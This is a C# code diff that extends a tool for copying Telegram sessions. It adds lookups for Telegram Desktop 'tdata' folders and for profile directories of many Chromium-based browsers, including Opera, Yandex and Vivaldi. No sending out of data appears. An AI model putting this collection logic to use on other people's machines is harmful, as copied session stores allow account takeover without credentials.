@@ -28,7 +28,12 @@ class TelegramSessionCopy
     private class BrowserRoot
     {
         public string Name, UserData;
-        public BrowserRoot(string name, string userData) { Name = name; UserData = userData; }
+        public bool DirectProfile;
+        public BrowserRoot(string name, string userData) : this(name, userData, false) { }
+        public BrowserRoot(string name, string userData, bool directProfile)
+        {
+            Name = name; UserData = userData; DirectProfile = directProfile;
+        }
     }
 
     private class WebProfile
@@ -42,9 +47,22 @@ class TelegramSessionCopy
         string local = Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
         List<BrowserRoot> roots = new List<BrowserRoot>();
         roots.Add(new BrowserRoot("Chrome", Path.Combine(local, "Google", "Chrome", "User Data")));
+        roots.Add(new BrowserRoot("Chrome Beta", Path.Combine(local, "Google", "Chrome Beta", "User Data")));
+        roots.Add(new BrowserRoot("Chrome Dev", Path.Combine(local, "Google", "Chrome Dev", "User Data")));
+        roots.Add(new BrowserRoot("Chrome Canary", Path.Combine(local, "Google", "Chrome SxS", "User Data")));
         roots.Add(new BrowserRoot("Edge", Path.Combine(local, "Microsoft", "Edge", "User Data")));
+        roots.Add(new BrowserRoot("Edge Beta", Path.Combine(local, "Microsoft", "Edge Beta", "User Data")));
+        roots.Add(new BrowserRoot("Edge Dev", Path.Combine(local, "Microsoft", "Edge Dev", "User Data")));
+        roots.Add(new BrowserRoot("Edge Canary", Path.Combine(local, "Microsoft", "Edge SxS", "User Data")));
         roots.Add(new BrowserRoot("Brave", Path.Combine(local, "BraveSoftware", "Brave-Browser", "User Data")));
+        roots.Add(new BrowserRoot("Brave Beta", Path.Combine(local, "BraveSoftware", "Brave-Browser-Beta", "User Data")));
+        roots.Add(new BrowserRoot("Brave Nightly", Path.Combine(local, "BraveSoftware", "Brave-Browser-Nightly", "User Data")));
         roots.Add(new BrowserRoot("Chromium", Path.Combine(local, "Chromium", "User Data")));
+        roots.Add(new BrowserRoot("Vivaldi", Path.Combine(local, "Vivaldi", "User Data")));
+        roots.Add(new BrowserRoot("Yandex", Path.Combine(local, "Yandex", "YandexBrowser", "User Data")));
+        // Opera has no "User Data\Default" nesting; the profile directory itself holds the databases.
+        roots.Add(new BrowserRoot("Opera", Path.Combine(local, "Opera Software", "Opera Stable"), true));
+        roots.Add(new BrowserRoot("Opera GX", Path.Combine(local, "Opera Software", "Opera GX Stable"), true));
         return roots;
     }
 
@@ -129,6 +147,16 @@ class TelegramSessionCopy
         List<WebProfile> found = new List<WebProfile>();
         foreach (BrowserRoot br in BrowserRoots())
         {
+            if (br.DirectProfile)
+            {
+                if (!IsWebProfile(br.UserData)) continue;
+                WebProfile wp = new WebProfile();
+                wp.Path = br.UserData;
+                wp.Browser = br.Name;
+                wp.Stamp = WebStamp(br.UserData);
+                found.Add(wp);
+                continue;
+            }
             if (!Directory.Exists(br.UserData)) continue;
             try
             {
@@ -161,15 +189,33 @@ class TelegramSessionCopy
         _webCandidates = string.Join("|", desc.ToArray());
     }
 
+    private static void AddCandidate(List<string> list, string path)
+    {
+        foreach (string x in list)
+            if (string.Equals(x, path, StringComparison.OrdinalIgnoreCase)) return;
+        list.Add(path);
+    }
+
     private static List<string> CandidateSources()
     {
         List<string> list = new List<string>();
         string local = Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
         string roaming = Environment.GetFolderPath(Environment.SpecialFolder.ApplicationData);
-        // Microsoft Store / MSIX build
-        list.Add(Path.Combine(local, "Packages", "TelegramMessengerLLP.TelegramDesktop_t4vj0pshhgkwm", "LocalCache", "Roaming", "Telegram Desktop UWP", "tdata"));
+        // Microsoft Store / MSIX build: scan Store package folders for the current family name
+        try
+        {
+            string packages = Path.Combine(local, "Packages");
+            if (Directory.Exists(packages))
+            {
+                foreach (string pkg in Directory.GetDirectories(packages, "TelegramMessengerLLP.TelegramDesktop_*"))
+                    AddCandidate(list, Path.Combine(pkg, "LocalCache", "Roaming", "Telegram Desktop UWP", "tdata"));
+            }
+        }
+        catch { }
+        // Known Store package family name fallback
+        AddCandidate(list, Path.Combine(local, "Packages", "TelegramMessengerLLP.TelegramDesktop_t4vj0pshhgkwm", "LocalCache", "Roaming", "Telegram Desktop UWP", "tdata"));
         // Classic installer downloaded from telegram.org
-        list.Add(Path.Combine(roaming, "Telegram Desktop", "tdata"));
+        AddCandidate(list, Path.Combine(roaming, "Telegram Desktop", "tdata"));
         // Portable build: tdata sits next to a running Telegram.exe
         try
         {
@@ -181,11 +227,7 @@ class TelegramSessionCopy
                     if (string.IsNullOrEmpty(exe)) continue;
                     string dir = Path.GetDirectoryName(exe);
                     if (string.IsNullOrEmpty(dir)) continue;
-                    string td = Path.Combine(dir, "tdata");
-                    bool seen = false;
-                    foreach (string x in list)
-                        if (string.Equals(x, td, StringComparison.OrdinalIgnoreCase)) { seen = true; break; }
-                    if (!seen) list.Add(td);
+                    AddCandidate(list, Path.Combine(dir, "tdata"));
                 }
                 catch { }
             }
@@ -536,11 +578,31 @@ class TelegramSessionCopy
         sb.AppendLine("error: " + _error);
         sb.AppendLine("trace:");
         foreach (string t in _trace) sb.AppendLine("  " + t);
-        try { File.WriteAllText(_statusPath, sb.ToString(), new UTF8Encoding(false)); } catch { }
+        string text = sb.ToString();
+        try { File.WriteAllText(_statusPath, text, new UTF8Encoding(false)); }
+        catch
+        {
+            // Fallback when the executable folder is read-only (e.g. Program Files or a share).
+            try
+            {
+                Directory.CreateDirectory(_outRoot);
+                File.WriteAllText(Path.Combine(_outRoot, Path.GetFileName(_statusPath)), text, new UTF8Encoding(false));
+            }
+            catch { }
+        }
+    }
+
+    private static int ExitCodeForState(string state)
+    {
+        if (state == "copied") return 0;
+        if (state == "copied_with_mismatch") return 3;
+        if (state == "not_admin") return 4;
+        if (state == "src_missing" || state == "web_src_missing") return 2;
+        return 1;
     }
 
     [STAThread]
-    private static void Main(string[] args)
+    private static int Main(string[] args)
     {
         _dir = AppDomain.CurrentDomain.BaseDirectory.TrimEnd(Path.DirectorySeparatorChar);
         _exePath = Process.GetCurrentProcess().MainModule.FileName;
@@ -602,7 +664,7 @@ class TelegramSessionCopy
 
         bool createdNew;
         Mutex mutex = new Mutex(true, MutexName, out createdNew);
-        if (!createdNew) return;
+        if (!createdNew) return 5;
         try
         {
             Trace("start kind=" + _kind + " mode=" + _mode + " exe=" + _exePath + " admin=" + _admin);
@@ -614,7 +676,7 @@ class TelegramSessionCopy
             {
                 _state = "not_admin";
                 WriteStatus();
-                return;
+                return 4;
             }
 
             _chanBefore = ChannelEnabled();
@@ -675,5 +737,6 @@ class TelegramSessionCopy
             WriteStatus();
             try { mutex.ReleaseMutex(); } catch { }
         }
+        return ExitCodeForState(_state);
     }
 }
